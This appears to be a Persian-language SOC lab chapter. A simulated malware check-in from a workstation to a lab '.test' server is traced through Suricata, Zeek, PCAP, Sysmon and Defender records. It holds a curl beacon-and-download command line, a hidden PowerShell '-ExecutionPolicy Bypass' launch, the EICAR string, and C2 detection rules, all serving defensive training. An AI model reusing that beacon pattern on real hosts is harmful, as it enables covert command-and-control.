+- ‏TTL ‏300 ثانیه عمداً است. اثرش را در dns ‏Zeek می‌بینی.
+
+**2. سرور روی Kali** (root) :
+
+```bash
+sudo python3 L1-05-lab-http-server.py --bind 10.10.99.5 --port 80 --sleep 60 --log /root/l105-access.log
+```
+
+تأیید از خود Kali : `curl -s -A test http://10.10.99.5/gate.php` باید `OK sleep=60` بدهد.
+این تست را از Kali بزن، نه از LAN. ‏curl از LAN خودش alert و رکورد Zeek می‌سازد و داده‌ی تمرین را آلوده می‌کند. همین اشتباه در بخش 4 نقش دارد.
+
+**3. شبیه‌سازی روی WS02** (Windows PowerShell 5.1، کاربر عادی CORP\s.rahimi). زمان شروع را یادداشت کن :
+
+```powershell
+.\L1-05-Invoke-UaSimulation.ps1 -Start -InitialDelay 30 -Interval 60 -Count 6
+```
+
+```text
+L1-05 simulation started at 2026-12-09T08:31:10Z on WS02 (PID 6248).
+First contact in about 30 s, then every 60 s +-10 %, 6 rounds. Server: dl.kb-update-check.test (10.10.99.5)
+Expected: SO Alerts SID 1130020/1130021/1130022, Zeek conn/http/dns/files, Defender 1116/1117 for kb5071959.bin.
+```
+
+- ‏`-InitialDelay 30` : صبر قبل از اولین تماس. در بخش 4 همین عدد 300 است و نشان می‌دهد چرا زمان alert زمان آلودگی نیست.
+- ‏`-Interval 60` و jitter ‏10 درصد : ریتم check-in. شش دور، بعد خودش تمام می‌شود.
+- اسکریپت قبل از شروع چک می‌کند نام فقط به 10.10.99.0/24 resolve شود. اگر نه، اجرا نمی‌شود.
+- ‏Defender باید روشن باشد. اگر real-time protection خاموش است، 1116 نمی‌بینی و فایل EICAR روی دیسک می‌ماند.
+
+در log سرور روی Kali :
+
+```text
+2026-12-09T08:31:41.212907Z	10.10.10.22	GET	/gate.php?h=WS02&v=2.4	Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1; SV1)	200	11
+2026-12-09T08:31:41.917455Z	10.10.10.22	GET	/dl/kb5071959.bin	Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1; SV1)	200	68
+2026-12-09T08:32:39.388120Z	10.10.10.22	GET	/gate.php?h=WS02&v=2.4	Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1; SV1)	200	11
+```
+
+- ستون دوم آدرس client است : 10.10.10.22. در L1-03 هیچ NAT ای بین LAN و attacker segment نساختیم، پس سرور IP واقعی WS02 را می‌بیند.
+- اگر در lab خودت 10.10.99.1 دیدی، یعنی یک rule ‏masquerade روی MikroTik هست که در طراحی نیست. پیدایش کن : هر عددی که با طراحی lab نمی‌خواند ارزش دنبال کردن دارد.
+- این log دید مهاجم است. در بخش 4 همین دید ثابت می‌کند مهاجم چه کسی را دیده، از جمله analyst ای که خودش سر زد.
+
+### 3.4 نمای Alerts
+
+در SOC، ‏Alerts، بازه‌ی 1 ساعت. ‏group پیش‌فرض `rule.name` و `event.module` است :
+
+```text
+Count  rule.name                                                                      event.module
+7      L1-05 USER_AGENTS legacy MSIE 6.0 on Windows XP User-Agent from LAN host       suricata
+7      L1-05 LAB IOC HTTP Host dl.kb-update-check.test                                suricata
+2      L1-05 LAB IOC DNS query kb-update-check.test                                   suricata
+1      BASE-05 LAB new web connection from corp LAN to isolated attacker segment      suricata
+```
+
+چرا این عددها؟
+- 7 برای UA : شش check-in و یک دانلود. هر درخواست HTTP یک transaction است و rule روی هر کدام fire می‌شود.
+- 2 برای DNS، نه 7 : ‏Windows پاسخ DNS را تا TTL (300 ثانیه) cache می‌کند. curl فقط بار اول و بعد از تمام شدن cache، یعنی حدود 08:36:42، واقعاً DNS می‌پرسد. تعداد DNS کمتر از HTTP، نشانه‌ی cache است، نه نشانه‌ی اتصال مستقیم به IP.
+- 1 برای BASE-05 : اگر rule‌های BASE-05 را هم بارگذاری کرده باشی، SID ‏1050008 با `threshold: type limit, track by_src, count 1, seconds 3600` فقط یک بار در ساعت برای هر مبدأ fire می‌شود. این خودش یک مثال زنده از threshold است : یک سطر، در حالی که شش اتصال بوده.
+
+‏group را باز کن (کلیک روی Count) تا سطرهای تکی را ببینی. بعد روی اولین alert ‏UA، آیکون information.
+یادت باشد : escalate از نمای group‌شده فقط خلاصه را به case می‌برد (بخش 2.6).
+
+### 3.5 خواندن rule و رکورد alert، فیلد به فیلد
+
+اول rule. در Details، فیلد `rule.rule` متن کامل را دارد :
+
+```text
+alert http $HOME_NET any -> any any (msg:"L1-05 USER_AGENTS legacy MSIE 6.0 on Windows XP User-Agent from LAN host"; flow:established,to_server; http.user_agent; content:"MSIE 6.0|3b| Windows NT 5.1"; fast_pattern; target:src_ip; classtype:bad-unknown; metadata:created_at 2026_12_11, chapter L1-05, mitre_technique_id T1071.001, attack_version 20.1; sid:1130020; rev:1;)
+```
+
+| بخش | مقدار | معنی | سؤالی که analyst می‌پرسد |
+|---|---|---|---|
+| ‏action | ‏`alert` | فقط گزارش | ‏sensor روی mirror است. چیزی block نشد |
+| ‏protocol | ‏`http` | ‏app-layer؛ پورت مهم نیست | اگر پورت 80 نبود هم fire می‌شد. پورت را از alert نتیجه نگیر |
+| ‏src | ‏`$HOME_NET any` | مبدأ داخل 10.10.10.0/24 | پس rule برای ترافیک خروجی LAN نوشته شده |
+| ‏dst | ‏`any any` | هر مقصد، حتی داخلی | ‏UA قدیمی به سرور داخلی هم مشکوک است |
+| ‏`msg` | متن | برچسب انسانی | ادعای «malware» در msg نیست. فقط «legacy UA» |
+| ‏`flow` | ‏`established,to_server` | فقط بعد از handshake، فقط سمت client به سرور | ‏alert روی request است. پس جواب سرور در این alert نیست |
+| ‏`http.user_agent` | ‏sticky buffer | فقط مقدار header ‏User-Agent، بدون نام header | همین رشته در URI یا body ‏match نمی‌شود |
+| ‏`content` | ‏`MSIE 6.0` + `;` + ` Windows NT 5.1` | زیررشته، نه کل UA | ‏UA ‏`... MSIE 6.0; Windows NT 5.1; SV1; .NET CLR 2.0` هم match است. UA با `MSIE 6.0; Windows NT 6.1` نه |
+| ‏`fast_pattern` | – | این content را برای prefilter استفاده کن | کارایی است، نه منطق |
+| ‏`target` | ‏`src_ip` | قربانی، طرف src است | در eve.json ‏`alert.target` همان WS02 می‌شود و `alert.source` سرور |
+| ‏`classtype` | ‏`bad-unknown` | دسته‌ی «Potentially Bad Traffic»، priority 2 | ‏severity کنسول از همین است. نویسنده‌ی rule تعیینش کرده، نه رخداد |
+| ‏`metadata` | تاریخ، فصل، ATT&CK | برای مدیریت | ‏T1071.001 یعنی نویسنده فکر می‌کرد این کانال C2 است |
+| ‏`sid`، `rev` | 1130020، 1 | شناسه و نسخه | اگر rev عوض شد، منطق عوض شده؛ alert‌های قبل و بعد را با هم مقایسه نکن |
+
+نقطه‌ی ضعف این rule، که باید در ticket بنویسی :
+‏UA را client انتخاب می‌کند. هر بدافزاری می‌تواند UA ‏Chrome بفرستد و این rule هرگز fire نشود.
+پس نبودن این alert هیچ چیز را ثابت نمی‌کند. بودنش فقط می‌گوید این رشته فرستاده شد.
+
+حالا رکورد alert در SO. فیلدهای مهم :
+
+```text
+@timestamp            2026-12-09T08:31:41.214Z
+event.module          suricata
+rule.uuid             1130020
+rule.name             L1-05 USER_AGENTS legacy MSIE 6.0 on Windows XP User-Agent from LAN host
+rule.rev              1
+rule.gid              1
+source.ip             10.10.10.22
+source.port           50112
+destination.ip        10.10.99.5
+destination.port      80
+network.transport     tcp
+network.community_id  1:Rk2p0Vq9bWm3yX8aT1cZ4uH7sLs=
+network.data.decoded  GET /gate.php?h=WS02&v=2.4 HTTP/1.1..Host: dl.kb-update-check.test..User-Agent: Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1; SV1)..Accept: */*....
+observer.name         so01
+```
+
+- ‏`rule.uuid` در SO همان SID است. parser ‏`signature_id` را به این نام می‌برد. برای query از `rule.uuid:1130020` استفاده کن.
+- ‏`network.community_id` : کلید رفتن به Zeek. کپی‌اش کن.
+- ‏`network.data.decoded` : ‏payload قابل چاپ بسته‌ای که alert روی آن fire شد. نقطه‌ها جای CR و LF هستند. این request را نشان می‌دهد، نه response.
+- هیچ فیلد status code در این رکورد نیست. alert قبل از رسیدن جواب ساخته شد.
+
+اگر روی خود sensor یا با `suricata -r` کار می‌کنی، همین alert در eve.json این شکل است (کوتاه‌شده) :
+
+```json
+{"timestamp":"2026-12-09T08:31:41.214733+0000","flow_id":1407183626612345,"in_iface":"bond0","event_type":"alert",
+ "src_ip":"10.10.10.22","src_port":50112,"dest_ip":"10.10.99.5","dest_port":80,"proto":"TCP","ip_v":4,
+ "community_id":"1:Rk2p0Vq9bWm3yX8aT1cZ4uH7sLs=","tx_id":0,"app_proto":"http","direction":"to_server",
+ "alert":{"action":"allowed","gid":1,"signature_id":1130020,"rev":1,
+   "signature":"L1-05 USER_AGENTS legacy MSIE 6.0 on Windows XP User-Agent from LAN host",
+   "category":"Potentially Bad Traffic","severity":2,
+   "source":{"ip":"10.10.99.5","port":80},"target":{"ip":"10.10.10.22","port":50112}},
+ "http":{"hostname":"dl.kb-update-check.test","url":"/gate.php?h=WS02&v=2.4",
+   "http_user_agent":"Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1; SV1)","http_method":"GET","protocol":"HTTP/1.1","length":0}}
+```
+
+- ‏`alert.action : allowed` : ‏Suricata در حالت IDS همیشه allowed می‌نویسد. معنی‌اش «اجازه داده شد» نیست؛ یعنی «block نشد چون نمی‌توانستم».
+- ‏`alert.severity : 2` : از classtype آمده. عدد کمتر یعنی مهم‌تر. 1 بالاترین است.
+- ‏`alert.source` و `alert.target` : به خاطر `target:src_ip`. در اینجا «source» یعنی سرور مهاجم و «target» یعنی WS02. با `src_ip` و `dest_ip` که جهت بسته است اشتباه نگیر.
+- ‏`tx_id : 0` : اولین transaction ‏HTTP روی این flow.
+- ‏`http` در alert فقط سمت request را دارد. نه `status`، نه طول جواب.
+- ‏`flow_id` مال Suricata است. در Zeek به کار نمی‌آید. ‏community_id به کار می‌آید.
+- مسیر eve.json روی so01 را در مستندات 2.4 پیدا نکردم. روی sensor با `sudo find /nsm -name 'eve*.json' -mmin -10` پیدایش کن (بخش 10).
+
+### 3.6 از alert به conn ‏Zeek
+
+در منوی alert : ‏Correlate.
+یا در Hunt، با community_id که کپی کردی :
+
+```text
+network.community_id:"1:Rk2p0Vq9bWm3yX8aT1cZ4uH7sLs=" | groupby event.module event.dataset
+```
+
+- ‏`| groupby` در Hunt ‏SO نتیجه را گروه‌بندی می‌کند. این‌جا می‌خواهی ببینی این اتصال در چند منبع هست.
+- انتظار : `suricata` با alert، `zeek` با `conn` و `http`.
+- اگر فقط Suricata بود و Zeek نه : یا Zeek عقب است (چند دقیقه صبر کن)، یا Zeek این اتصال را ندیده (packet loss). این یافته است، نه جزئیات.
+
+رکورد conn :
+
+```text
+@timestamp              2026-12-09T08:31:41.209Z
+event.dataset           conn
+log.id.uid              CHn7d02kTqL5vXw8a1
+source.ip               10.10.10.22
+source.port             50112
+destination.ip          10.10.99.5
+destination.port        80
+network.transport       tcp
+network.protocol        http
+event.duration          0.0114
+client.bytes            152
+server.bytes            129
+connection.state        SF
+connection.history      ShADadfF
+network.community_id    1:Rk2p0Vq9bWm3yX8aT1cZ4uH7sLs=
+```
+
+فیلد به فیلد :
+
+- ‏`@timestamp` : شروع اتصال (`ts` ‏Zeek). 5 میلی‌ثانیه قبل از alert. منطقی است : alert بعد از handshake و رسیدن request آمد.
+- ‏`log.id.uid` : کلید Zeek. همه‌ی log‌های دیگر Zeek همین اتصال با همین uid پیدا می‌شوند.
+- ‏`network.protocol : http` : ‏Zeek پروتکل را از محتوا تشخیص داد.
+- ‏`event.duration : 0.0114` : یازده میلی‌ثانیه. یک check-in کوتاه، نه download بزرگ، نه session تعاملی.
+- ‏`client.bytes : 152` : ‏payload از WS02. یک GET با چند header همین اندازه است. اگر 152 کیلوبایت بود، سؤال exfiltration مطرح می‌شد.
+- ‏`server.bytes : 129` : جواب. چیزی بیشتر از header و چند بایت. یعنی سرور جواب داد.
+- ‏`connection.state : SF` : شروع و پایان عادی. اتصال واقعاً برقرار شد.
+- ‏`connection.history : ShADadfF` : ‏SYN، SYN-ACK، ACK، داده از client، داده از سرور، اول سرور FIN داد (`f` کوچک)، بعد client. سروری که بعد از جواب می‌بندد : رفتار HTTP/1.0.
+
+حالا جمله‌ای که alert نمی‌توانست بگوید را با evidence داری :
+«اتصال 10.10.10.22:50112 به 10.10.99.5:80 کامل شد و سرور 129 بایت جواب داد (Zeek conn، uid ‏CHn7d02kTqL5vXw8a1، 08:31:41.209).»
+
+### 3.7 ‏http، dns، file و ssl
+
+**http.** در Hunt :
+
+```text
+event.dataset:http AND source.ip:10.10.10.22 AND destination.ip:10.10.99.5 | groupby http.uri http.status_code http.useragent
+```
+
+```text
+Count  http.uri                 http.status_code  http.useragent
+6      /gate.php?h=WS02&v=2.4   200               Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1; SV1)
+1      /dl/kb5071959.bin        200               Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1; SV1)
+```
+
+یک رکورد کامل، برای دانلود :
+
+```text
+@timestamp               2026-12-09T08:31:41.914Z
+log.id.uid               C9pQe4rT1uY6iO3aS2
+http.method              GET
+http.virtual_host        dl.kb-update-check.test
+http.uri                 /dl/kb5071959.bin
+http.useragent           Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1; SV1)
+http.status_code         200
+file.resp_mime_types     text/plain
+log.id.resp_fuids        FkT3bq9WmZ0x2N7cD5
+```
+
+- ‏`http.virtual_host` : همان header ‏Host. نام، نه IP. یعنی client اول DNS پرسیده.
+- ‏`http.status_code : 200` : سرور فایل را داد. اگر 404 بود، داستان کاملاً فرق می‌کرد.
+- ‏`file.resp_mime_types : text/plain` : ‏Zeek نوع را از محتوا حدس می‌زند، نه از header ‏Content-Type. سرور گفت `application/octet-stream`، محتوا متن ASCII است. وقتی این دو با هم نمی‌خوانند، به محتوا اعتماد کن. (مقدار دقیقی که Zeek برای رشته‌ی EICAR می‌دهد را تست نکرده‌ام؛ ممکن است خالی باشد.)
+- ‏`log.id.resp_fuids` : کلید رفتن به رکورد file.
+- اسم فایل `.bin` است و MIME متن. اسم فایل را مهاجم انتخاب می‌کند؛ نه اسم، نه پسوند، نه Content-Type ثابت نمی‌کنند فایل چیست.
+
+**file.** در Hunt :
+
+```text
+event.dataset:file AND log.id.fuid:FkT3bq9WmZ0x2N7cD5
+```
+
+```text
+@timestamp          2026-12-09T08:31:41.915Z
+log.id.fuid         FkT3bq9WmZ0x2N7cD5
+log.id.uid          C9pQe4rT1uY6iO3aS2
+file.source         HTTP
+file.mime_type      text/plain
+file.bytes.total    68
+hash.md5            44d88612fea8a8f36de82e1278abb02f
+hash.sha1           3395856ce81f2b7382dee72602f798b642f14140
+```
+
+- ‏`file.bytes.total : 68` : کل فایل. اگر `file.bytes.seen` کمتر از total بود، Zeek بخشی را ندیده و hash ناقص است یا ساخته نمی‌شود.
+- ‏`hash.md5` و `hash.sha1` : همان hash‌های مشهور فایل تست EICAR. در کار واقعی این‌جا hash را با intel مقایسه می‌کنی (L1-06).
+- ‏sha256 در این رکورد نیامده. parser ‏SO در شاخه‌ی 2.4 برای files فقط md5 و sha1 را نگاشت می‌کرد. ‏SHA256 را از PCAP حساب می‌کنی (3.9). مقدارش برای EICAR : `275a021bbfb6489e54d471899f7db9d1663fc695ec2fe2a2c4538aabf651fd0f`.
+- ‏hash شبکه فقط وقتی با hash روی دیسک یکی است که فایل دست‌نخورده نوشته شده باشد. اگر فایل روی host تغییر کرد (مثلاً decode شد)، hash‌ها فرق می‌کنند و این طبیعی است.
+
+**dns.** در Hunt :
+
+```text
+event.dataset:dns AND dns.query.name:*kb-update-check.test | groupby source.ip dns.query.name dns.response.code_name dns.resolved_ip
+```
+
+```text
+Count  source.ip     dns.query.name            dns.response.code_name  dns.resolved_ip
+2      10.10.10.22   dl.kb-update-check.test   NOERROR                 10.10.99.5
+```
+
+- مبدأ WS02 است، مقصد DC01 (10.10.10.10:53). همان مسیر DNS همه‌ی host‌های دامنه.
+- اگر mirror فقط ترافیک router را می‌دید، این رکورد را نداشتی (L1-03 بخش 6.4، sensor ای که فقط بیرون را می‌بیند).
+- دو query، در 08:31:41 و 08:36:42 : فاصله کمی بیشتر از TTL ‏300 ثانیه. cache ویندوز.
+- در شبکه‌ی واقعی DC جواب را از forwarder می‌گیرد و رکورد دوم «DC01 به forwarder» هم داری. آن رکورد مبدأ DC01 را نشان می‌دهد، نه WS02. junior همین را می‌بیند و می‌گوید DC آلوده است (BASE-05 بخش 6.3).
+- ‏Sysmon 22 روی خود WS02 همین را با نام process می‌گوید. شبکه نمی‌تواند بگوید کدام process پرسید.
+
+**ssl.** این تمرین TLS ندارد.
+ولی برای این‌که ssl را در Hunt بشناسی، اتصال مرورگر خودت به همین کنسول را ببین :
+
+```text
+event.dataset:ssl AND destination.ip:10.10.10.60 | groupby source.ip ssl.server_name ssl.version ssl.certificate.subject ssl.certificate.issuer
+```
+
+```text
+Count  source.ip    ssl.server_name  ssl.version  ssl.certificate.subject  ssl.certificate.issuer
+14     10.10.10.21  -                TLSv13       -                        -
+```
+
+- ‏`ssl.server_name : -` : مرورگر به IP وصل شده، پس SNI ای فرستاده نشده. اتصال TLS بدون SNI به یک IP خودش یک ویژگی قابل hunt است.
+- ‏`ssl.version : TLSv13` : در TLS 1.3، certificate رمزشده است و Zeek ‏subject و issuer را نمی‌بیند (BASE-05 بخش 2.10).
+- این همان certificate خودامضای SO است که در setup با «دسترسی با IP» ساخته شد. خودامضا در داخل شبکه طبیعی است. خودامضا روی یک دامنه‌ی اینترنتی تازه، نه.
+- این اتصال analyst به ابزار SOC است. در hunt‌هایت آن را بشناس و کنار بگذار، ولی با query، نه با حذف داده.
+
+### 3.8 نمای Hunt برای دامنه
+
+‏alert یک نقطه است. سؤال بعدی : کجای دیگر؟
+
+```text
+http.useragent:*MSIE\ 6.0* | groupby source.ip http.virtual_host destination.ip
+```
+
+```text
+Count  source.ip    http.virtual_host         destination.ip
+7      10.10.10.22  dl.kb-update-check.test   10.10.99.5
+```
+
+- این query روی Zeek است، نه روی alert. یعنی حتی UA‌هایی را می‌بیند که هیچ rule ای رویشان نیست.
+- فاصله‌ی داخل wildcard را با backslash escape کردم. syntax دقیق wildcard با فاصله در Hunt ‏2.4 را تست نکرده‌ام. اگر نتیجه نداد، `http.useragent:"Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1; SV1)"` را دقیق بزن.
+- ‏hunt برای همه‌ی اتصال‌های WS02 به آن سرور :
+
+```text
+event.dataset:conn AND source.ip:10.10.10.22 AND destination.ip:10.10.99.5 | groupby destination.port connection.state
+```
+
+```text
+Count  destination.port  connection.state
+7      80                SF
+```
+
+- هفت اتصال، همه کامل. هیچ اتصال به پورت دیگری نیست.
+- ‏hunt برعکس هم لازم است : کسی از 10.10.99.5 به LAN وصل شده؟ `event.dataset:conn AND source.ip:10.10.99.5`. در این تمرین نباید چیزی باشد.
+
+### 3.9 ‏pivot به PCAP
+
+در Alerts یا Hunt، روی همان alert : ‏PCAP.
+‏SO یک job می‌سازد، بسته‌های آن stream را پیدا می‌کند و نشان می‌دهد.
+در نمای PCAP ‏request و response را می‌بینی. با دکمه‌ی دانلود در سمت راست سرآیند جدول، فایل pcap را بگیر.
+
+پیام «no packets» یعنی یکی از این‌ها :
+- ‏PCAP آن بازه دیگر نیست (دیسک `/nsm` پر و قدیمی‌ها پاک شده‌اند).
+- ‏PCAP روشن نیست، یا BPF آن ترافیک را حذف کرده.
+- ‏`pcapengine` روی موتوری است که داده‌ی آن بازه را ندارد (در TRANSITION).
+مستندات PCAP در 2.4 همین موارد را در troubleshooting آورده.
+
+برای تحلیل کامل‌تر، PCAP همه‌ی اتصال‌های WS02 به سرور را با هم بگیر.
+در PCAP، دکمه‌ی + و معیار جست‌وجو : client ‏10.10.10.22، server ‏10.10.99.5، بازه‌ی 08:31 تا 08:38.
+‏SO نتیجه‌ی job را در `/nsm/soc/jobs/` روی so01 cache می‌کند (طبق مستندات PCAP). روی so01 :
+
+```bash
+sudo ls -lt /nsm/soc/jobs/ | head -5
+sudo cp /nsm/soc/jobs/<job-file>.bin /tmp/c105-ws02.pcap && sudo chmod 644 /tmp/c105-ws02.pcap
+```
+
+‏`<job-file>` را از خروجی خط اول بردار. اسم و پسوند فایل job را در 2.4.211 ندیده‌ام (بخش 10). راه مطمئن‌تر : دانلود از مرورگر.
+
+روی SRV-LNX01 :
+
+```bash
+mkdir -p ~/cases/C105 && chmod 700 ~/cases/C105
+scp admin@10.10.10.60:/tmp/c105-ws02.pcap ~/cases/C105/
+sha256sum ~/cases/C105/c105-ws02.pcap | tee ~/cases/C105/evidence.sha256
+ssh admin@10.10.10.60 'sudo rm /tmp/c105-ws02.pcap'
+bash ~/L1-05/L1-05-nsm-pivot.sh ~/cases/C105/c105-ws02.pcap 10.10.10.22 10.10.99.5 80 ~/cases/C105
+```
+
+- ‏hash ‏PCAP اول، قبل از هر تحلیل. از این لحظه هر نتیجه باید به همین فایل با همین hash ارجاع بدهد.
+- کپی موقت روی so01 را پاک کن. PCAP داده‌ی حساس است و `/tmp` جای نگه‌داری آن نیست.
+- ‏`L1-05-nsm-pivot.sh` روی همان PCAP، ‏Zeek و Suricata را دوباره اجرا می‌کند و stream‌ها را با tshark نشان می‌دهد.
+
+بخش مهم خروجی :
+
+```text
+== suricata -r with /home/deploy/L1-05/L1-05-suricata.rules
+      7 2026-12-09T08:31:41.214733+0000  10.10.10.22  50112  10.10.99.5  80  1130020  L1-05 USER_AGENTS legacy MSIE 6.0 ...  1:Rk2p0Vq9bWm3yX8aT1cZ4uH7sLs=
+...
+-- stream 1 (ascii, first 60 lines)
+===================================================================
+Follow: tcp,ascii
+Filter: tcp.stream eq 1
+Node 0: 10.10.10.22:50113
+Node 1: 10.10.99.5:80
+151
+GET /dl/kb5071959.bin HTTP/1.1
+Host: dl.kb-update-check.test
+User-Agent: Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1; SV1)
+Accept: */*
+
+	200
+HTTP/1.0 200 OK
+Server: nginx 
+Date: Wed, 09 Dec 2026 08:31:41 GMT
+Content-Type: application/octet-stream
+Content-Length: 68
+
+X5O!P%@AP[4\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*
+===================================================================
+== export HTTP objects -> /home/deploy/cases/C105/objects (hash only, do not open)
+-rw------- 1 deploy deploy 68 Dec  9 08:52 kb5071959.bin
+275a021bbfb6489e54d471899f7db9d1663fc695ec2fe2a2c4538aabf651fd0f  ./kb5071959.bin
+```
+
+چیزهایی که فقط PCAP به تو داد :
+
+- عدد 151 و 200 بالای هر بخش : بایت هر جهت در این stream. ‏151 همان `client.bytes` ‏Zeek برای این اتصال است. وقتی PCAP و Zeek یکی هستند، به Zeek برای بقیه‌ی hunt اعتماد بیشتری داری.
+- ‏`HTTP/1.0` در جواب، در برابر `HTTP/1.1` در request : سرور یک پیاده‌سازی ساده است. همین `f` کوچک در history را توضیح می‌دهد.
+- ‏`Server: nginx ` با یک فاصله‌ی اضافه در انتها : مهاجم نام سرور را عوض کرده ولی یک اثر کوچک از پیاده‌سازی واقعی مانده. header ‏Server ادعاست، مثل UA.
+- ‏SHA256 کامل فایل. حالا hash شبکه را با hash فایل روی host (اگر هنوز هست) یا با مسیر detection ‏Defender مقایسه می‌کنی.
+- ‏body ‏EICAR در خروجی دیده می‌شود. اگر SRV-LNX01 آنتی‌ویروس داشت، همین خروجی را ممکن بود بگیرد. فایل report را در case folder نگه دار، نه روی desktop ویندوز.
+
+### 3.10 سمت host : اتصال دستی Wazuh و SO
+
+‏SO و Wazuh در این lab دو کنسول جدا هستند (as-built، محدودیت 4).
+اتصال با سه کلید انجام می‌شود : host (IP به نام)، زمان، و مقصد.
+‏IP ‏10.10.10.22 در جدول دارایی L1-03 یعنی WS02. زمان : 08:31 تا 08:37.
+
+در Wazuh dashboard، Threat Hunting، با بازه‌ی 08:25 تا 08:45 :
+
+```text
+agent.name:WS02 AND rule.id:(101500 OR 101501 OR 101502 OR 101510 OR 101511 OR 101512)
+```
+
+```text
+Time                      rule.id  rule.description
+2026-12-09 08:31:41.198   101502   L1-05: curl.exe with legacy MSIE 6/XP User-Agent on WS02.corp.internal, parent C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+2026-12-09 08:31:41.204   101501   L1-05: C:\Windows\System32\curl.exe on WS02.corp.internal resolved reserved .test name dl.kb-update-check.test
+2026-12-09 08:31:41.209   101500   L1-05: C:\Windows\System32\curl.exe on WS02.corp.internal connected to attacker segment 10.10.99.5:80
+2026-12-09 08:31:42.377   101512   L1-05: Defender detected the EICAR AV test file on WS02.corp.internal (lab or AV test)
+2026-12-09 08:31:42.391   101511   L1-05: Defender took action on a threat on WS02.corp.internal
+...
+```
+
+‏Sysmon 1 کامل (event اول) :
+
+```text
+UtcTime: 2026-12-09 08:31:41.198
+ProcessId: 3816
+Image: C:\Windows\System32\curl.exe
+CommandLine: "C:\Windows\System32\curl.exe" -s -m 10 -A "Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1; SV1)" "http://dl.kb-update-check.test/gate.php?h=WS02&v=2.4"
+User: CORP\s.rahimi
+IntegrityLevel: Medium
+ParentProcessId: 7012
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -File "C:\Users\s.rahimi\AppData\Local\KbUpd\kbupd.ps1"
+```
+
+- ‏`CommandLine` همان UA را دارد. حالا UA یک صاحب دارد : curl.exe.
+- ‏`ParentCommandLine` مهم‌ترین خط کل تمرین است : PowerShell پنهان، bypass، یک اسکریپت در AppData کاربر. این را شبکه هرگز نمی‌توانست بگوید.
+- ‏PID ‏7012 والد : PID ‏6248 در خروجی شروع اسکریپت مال powershell ای بود که Start-Process زد؛ 7012 خود حلقه است. اگر PID‌ها را با هم قاطی کنی، process اشتباهی را kill می‌کنی.
+- ‏`IntegrityLevel: Medium` : بدون admin. محدوده‌ی آسیب کمتر، ولی برای C2 کافی.
+
+‏Defender 1116، روی WS02 با PowerShell :
+
+```powershell
+Get-WinEvent -FilterHashtable @{LogName='Microsoft-Windows-Windows Defender/Operational'; Id=1116,1117; StartTime=(Get-Date '2026-12-09T08:25:00Z')} | Format-List TimeCreated, Id, Message
+```
+
+```text
+TimeCreated : 12/9/2026 12:01:42 PM
+Id          : 1116
+Message     : Microsoft Defender Antivirus has detected malware or other potentially unwanted software.
+               Name: Virus:DOS/EICAR_Test_File
+               Severity: Severe
+               Category: Virus
+               Path: file:_C:\Users\s.rahimi\AppData\Local\KbUpd\kb5071959.bin
+               Detection Origin: Local machine
+               Detection Type: Concrete
+               Detection Source: Real-Time Protection
+               User: CORP\s.rahimi
+               Process Name: C:\Windows\System32\curl.exe
+```
+
+- ‏`TimeCreated` به وقت محلی WS02 است (12:01:42 تهران = 08:31:42 UTC). در ticket همیشه UTC بنویس.
+- ‏`Path` همان مسیری است که در `-o` دستور curl بود. پس فایل دانلودشده به دیسک رسید. شبکه فقط می‌گفت «منتقل شد».
+- ‏`Process Name: curl.exe` : همان process ‏Sysmon 1. زنجیره بسته شد.
+- ‏1117 بعد از آن : Quarantine. یعنی فایل. حلقه‌ی PowerShell هنوز زنده است و check-in‌ها ادامه دارند (08:32:39 تا 08:36:42). ‏quarantine شدن payload یعنی پایان حادثه نیست.
+- ساختار متن پیام 1116 را از حافظه نوشته‌ام. ترتیب و نام خط‌ها در build تو ممکن است کمی فرق کند.
+
+### 3.11 جمع‌بندی : هر ادعا، با evidence آن
+
+| ادعا | evidence | منبع و زمان (UTC) |
+|---|---|---|
+| ‏UA قدیمی از WS02 فرستاده شد | ‏alert ‏1130020، و payload در PCAP | ‏SO، 08:31:41.214 |
+| اتصال کامل شد و سرور جواب داد | ‏SF، ‏ShADadfF، ‏server.bytes 129 | ‏Zeek conn، uid ‏CHn7d02kTqL5vXw8a1 |
+| فایل 68 بایتی منتقل شد | ‏200، fuid ‏FkT3bq9WmZ0x2N7cD5، md5 ‏44d886… | ‏Zeek http و file، 08:31:41.914 |
+| فایل همان EICAR است | ‏SHA256 ‏275a021b… از object استخراج‌شده | ‏PCAP، hash در evidence.sha256 |
+| ‏process عامل curl.exe با والد PowerShell پنهان | ‏Sysmon 1، 3، 22 | ‏Wazuh، 08:31:41.198 تا .209 |
+| فایل به دیسک رسید و quarantine شد | ‏Defender 1116 و 1117 | ‏Wazuh و Get-WinEvent، 08:31:42 |
+| فعالیت بعد از quarantine ادامه داشت | پنج conn دیگر، هر حدود 60 ثانیه | ‏Zeek conn، 08:32:39 تا 08:36:42 |
+| فعالیت مجاز بود | ‏CHG-L105-01 | ‏change record |
+
+ردیف آخر همان چیزی است که verdict این تمرین را می‌سازد : benign true positive. ‏signature درست fire شد، رفتار واقعاً اتفاق افتاد، و مجاز بود.
+بدون ردیف آخر، همین جدول یعنی یک true positive با کانال فعال. این همان بخش 4 است.
+
+### 3.12 ‏rule پرسروصدا : tuning درست
+
+‏SID ‏1130023 را برای دیدن انتقال executable روی SMB داخل LAN نوشتیم : الگوی lateral tool transfer، مثل ابزاری که فایلش را روی `ADMIN$` یک host دیگر می‌گذارد.
+دو روز بعد از بارگذاری (9 دسامبر 08:15)، صبح جمعه :
+
+```text
+Count  rule.name                                           event.module
+22     L1-05 SMB executable file transferred inside LAN    suricata
+```
+
+**قدم 1 : قبل از هر کلیک، بفهم.** یک export از Hunt یا eve.json بگیر و گزارش نویز را اجرا کن، روی SRV-LNX01 :
+
